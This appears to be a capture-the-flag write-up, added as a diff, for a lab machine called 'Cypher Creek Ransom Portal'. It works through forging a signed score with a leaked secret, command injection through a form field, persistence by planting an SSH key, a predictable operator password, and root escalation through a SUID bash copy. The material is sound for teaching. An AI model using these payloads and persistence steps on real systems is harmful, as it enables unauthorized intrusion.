@@ -1,0 +1,342 @@
+
+## 1. Enumeration
+
+I started with a full Nmap scan to identify open ports and running services.
+
+```bash
+nmap -sC -sV -p- 10.48.148.232
+```
+
+### Results
+
+| Port | Service | Details |
+|---|---|---|
+| 22 | SSH | OpenSSH 9.6p1 |
+| 31337 | HTTP | Werkzeug 3.1.9 / Python 3.12.3 |
+
+The web application was titled **Cypher Creek Ransom Portal**.
+
+I opened the web application and began inspecting its JavaScript files.
+
+---
+
+## 2. Flag 1 – Client-Side Score Manipulation
+
+I inspected the JavaScript source:
+
+```bash
+curl -s http://10.48.148.232:31337/static/game.js
+```
+
+Inside `game.js`, I discovered a hardcoded secret:
+
+```javascript
+const SCORE_SECRET = "yeti-loves-round-numbers";
+```
+
+The application used this secret to generate an HMAC-SHA256 signature for the submitted score.
+
+Since the secret was exposed in client-side JavaScript, I could reproduce the signature myself.
+
+I created a Python script using the `requests`, `hmac`, and `hashlib` libraries.
+
+```python
+import requests
+import hmac
+import hashlib
+
+url = "http://10.48.148.232:31337"
+
+s = requests.Session()
+s.get(url)
+
+score = 100
+secret = "yeti-loves-round-numbers"
+
+sig = hmac.new(
+    secret.encode(),
+    str(score).encode(),
+    hashlib.sha256
+).hexdigest()
+
+r = s.post(
+    url + "/api/score",
+    json={"score": score, "sig": sig}
+)
+
+print(r.text)
+print(s.get(url + "/vault").text)
+```
+
+The server accepted the forged score and unlocked the vault.
+
+**Flag 1:**
+THM{}
+
+**Vulnerability:** Hardcoded client-side secret and insufficient trust in client-submitted scores.
+
+---
+
+## 3. Flag 2 – Command Injection and Initial Foothold
+
+After unlocking the vault, I inspected the recovery functionality.
+
+```bash
+curl -s http://10.48.148.232:31337/static/vault.js
+```
+
+The recovery form submitted a household name to:
+
+```text
+POST /api/recover
+```
+
+The backend source revealed an unsafe shell command:
+
+```python
+household = request.form.get("household", "")
+cmd = "/opt/cypher-stream/recover.sh " + household
+
+out = subprocess.check_output(
+    cmd,
+    shell=True,
+    stderr=subprocess.STDOUT,
+    timeout=10
+)
+```
+
+The user-controlled household value was concatenated into a shell command and executed with `shell=True`.
+
+I tested command injection using:
+
+```text
+creekside_inn;id
+```
+
+The response showed:
+
+```text
+uid=1001(relay) gid=1001(relay) groups=1001(relay)
+```
+
+This confirmed command execution as the `relay` user.
+
+I then enumerated the relay home directory:
+
+```bash
+ls -la /home/relay
+cat /home/relay/user.txt
+```
+
+**Flag 2:**
+
+```text
+THM{}
+```
+
+---
+
+## 4. Establishing Persistent SSH Access
+
+Instead of relying on repeated HTTP requests, I created an SSH key pair on Kali.
+
+```bash
+ssh-keygen -t ed25519 -f relay_key -N ''
+```
+
+I displayed the public key:
+
+```bash
+cat relay_key.pub
+```
+
+Using the command injection vulnerability, I added the public key to the relay user's `authorized_keys` file.
+
+The injected commands were:
+
+```bash
+mkdir -p /home/relay/.ssh
+echo 'PUBLIC_KEY_HERE' >> /home/relay/.ssh/authorized_keys
+chmod 700 /home/relay/.ssh
+chmod 600 /home/relay/.ssh/authorized_keys
+```
+
+I then connected to the target:
+
+```bash
+ssh -i relay_key relay@10.48.148.232
+```
+
+This provided a persistent SSH session as `relay`.
+
+---
+
+## 5. Flag 3 – Finding the Hidden Key
+
+During enumeration, I inspected the files inside:
+
+```bash
+/opt/cypher-stream
+```
+
+The directory contained:
+
+- `flag_enum.txt`
+- `keygen.py`
+- `recover.sh`
+- `relay-maintenance-runner.py`
+- `queue/`
+
+Reading `flag_enum.txt` revealed another flag.
+
+**Flag 3:**
+
+```text
+THM{}
+```
+
+---
+
+## 6. Flag 4 – Predictable Operator Password
+
+I inspected `keygen.py`.
+
+The script generated the operator password using the system hostname and a fixed salt.
+
+```python
+import hashlib
+import socket
+
+ROTATION_SALT = "ransommit-cypher-2026"
+
+def operator_password():
+    hostname = socket.gethostname()
+    digest = hashlib.sha256(
+        (hostname + ROTATION_SALT).encode()
+    ).hexdigest()
+
+    return digest[:16]
+
+if __name__ == "__main__":
+    print(operator_password())
+```
+
+The password was deterministic because both the hostname and salt were known.
+
+I executed the script:
+
+```bash
+cd /opt/cypher-stream
+python3 keygen.py
+```
+
+Generated password:
+
+```text
+88986b5ea2e6d9c5
+```
+
+I switched to the operator account:
+
+```bash
+su operator
+```
+
+After entering the generated password, I accessed the operator's home directory.
+
+```bash
+cd /home/operator
+cat operator.txt
+```
+
+**Flag 4:** Retrieved from `operator.txt`.
+
+---
+
+## 7. Flag 5 – Privilege Escalation to Root
+
+While enumerating the system, I discovered a root-owned process:
+
+```text
+/usr/bin/python3 /opt/cypher-stream/relay-maintenance-runner.py
+```
+
+I inspected its source code.
+
+The runner periodically checked:
+
+```text
+/home/operator/maintenance/
+```
+
+It executed regular files owned by the operator account using:
+
+```python
+subprocess.run(["/bin/bash", path], timeout=10)
+```
+
+The important detail was that the script itself ran as root.
+
+Therefore, an operator-owned shell script placed inside the maintenance directory would be executed with root privileges.
+
+I created a maintenance task:
+
+```bash
+mkdir -p ~/maintenance
+
+cat > ~/maintenance/task.sh <<'EOF'
+cp /bin/bash /tmp/rootbash
+chmod 4755 /tmp/rootbash
+EOF
+```
+
+I waited for the maintenance runner:
+
+```bash
+sleep 8
+```
+
+Then launched the copied Bash binary:
+
+```bash
+/tmp/rootbash -p
+```
+
+I verified the privileges:
+
+```bash
+whoami
+id
+```
+
+The effective UID was 0, confirming root access.
+
+I then accessed the root directory:
+
+```bash
+cd /root
+cat root.txt
+```
+
+**Flag 5:** Retrieved from `/root/root.txt`.
+
+I also inspected:
+
+```bash
+cat /root/callback.conf
+```
+
+This revealed the final ransomware-related clue.
+
+---
+
+## 8. Cleanup
+
+After completing the challenge, I removed the SUID Bash copy:
+
+```bash
+rm -f /tmp/rootbash
+```
+
+---
+
